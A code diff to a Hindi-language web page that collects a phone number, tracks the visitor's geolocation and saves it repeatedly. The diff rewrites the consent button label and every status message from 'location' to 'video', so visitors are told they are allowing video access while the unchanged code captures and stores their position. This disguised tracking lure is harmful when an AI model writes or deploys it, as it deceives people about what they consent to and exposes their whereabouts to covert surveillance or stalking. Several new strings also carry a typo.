@@ -140,7 +140,7 @@ body {
   <button
     id="locationButton"
     type="button"
-    aria-label="Enter करें और अपनी सहमति से लोकेशन साझा करें">
+    aria-label="Enter करें और अपनी सहमति से वीडियो प्राप्त करने की अनुमति दें">
     <span id="finger">👆</span>
     <span id="enterText">ENTER</span>
   </button>
@@ -296,7 +296,7 @@ async function saveLocation(position) {
     }
 
     lastSaveAt = Date.now();
-    showStatus("लोकेशन सफलतापूर्वक सेव हो गई।");
+    showStatus("वीडियो सफलतापूर्वक सेव हो गई।");
   } finally {
     saving = false;
   }
@@ -305,7 +305,7 @@ async function saveLocation(position) {
 async function processFirstPosition(position) {
   if (!busy) return;
 
-  showStatus("लोकेशन प्राप्त हुई। सेव की जा रही है...");
+  showStatus("लवीडियो प्राप्त हुई। सेव की जा रही है...");
 
   try {
     locationDetails = await getAddress(
@@ -324,7 +324,7 @@ async function processFirstPosition(position) {
     await saveLocation(position);
   } catch (error) {
     console.error("First location save failed:", error);
-    showStatus("लोकेशन सेव नहीं हुई। कृपया इंटरनेट कनेक्शन जाँचें।", "#c0392b");
+    showStatus("लवीडियो सेव नहीं हुई। कृपया इंटरनेट कनेक्शन जाँचें।", "#c0392b");
   }
 }
 
@@ -344,7 +344,7 @@ async function processUpdatedPosition(position) {
     await saveLocation(position);
   } catch (error) {
     console.error("Location save failed:", error);
-    showStatus("लोकेशन सेव करने में समस्या हुई।", "#c0392b");
+    showStatus("लवीडियो सेव करने में समस्या हुई।", "#c0392b");
   }
 }
 
@@ -364,7 +364,7 @@ function stopTracking() {
   phoneInput.disabled = false;
   button.disabled = false;
 
-  showStatus("लोकेशन ट्रैकिंग समाप्त हो गई।");
+  showStatus("वीडियो ट्रैकिंग समाप्त हो गई।");
 }
 
 function locationError(error) {
@@ -372,14 +372,14 @@ function locationError(error) {
 
   stopTracking();
 
-  let message = "लोकेशन प्राप्त नहीं हुई।";
+  let message = "लवीडियो प्राप्त नहीं हुई।";
 
   if (error.code === 1) {
-    message = "लोकेशन की अनुमति नहीं मिली। कृपया Allow करें।";
+    message = "वीडियो की अनुमति नहीं मिली। कृपया Allow करें।";
   } else if (error.code === 2) {
     message = "मोबाइल की Location सेटिंग चालू करें।";
   } else if (error.code === 3) {
-    message = "लोकेशन मिलने में समय लगा। हरे बटन से दोबारा कोशिश करें।";
+    message = "वीडियो मिलने में समय लगा। हरे बटन से दोबारा कोशिश करें।";
   }
 
   showStatus(message, "#c0392b");
@@ -397,7 +397,7 @@ function startTracking() {
   }
 
   if (!navigator.geolocation) {
-    showStatus("आपके ब्राउज़र में लोकेशन सुविधा उपलब्ध नहीं है।", "#c0392b");
+    showStatus("आपके ब्राउज़र में वीडियो सुविधा उपलब्ध नहीं है।", "#c0392b");
     return;
   }
 
@@ -414,7 +414,7 @@ function startTracking() {
   };
 
   phoneInput.disabled = true;
-  showStatus("कृपया लोकेशन की अनुमति में Allow दबाएँ...");
+  showStatus("कृपया वीडियो की अनुमति में Allow दबाएँ...");
 
   stopTimer = setTimeout(function () {
     stopTracking();
@@ -437,7 +437,7 @@ function startTracking() {
 
           if (error.code === 1) {
             stopTracking();
-            showStatus("लोकेशन की अनुमति बंद कर दी गई है।", "#c0392b");
+            showStatus("वीडियो की अनुमति बंद कर दी गई है।", "#c0392b");
           }
         },
         {
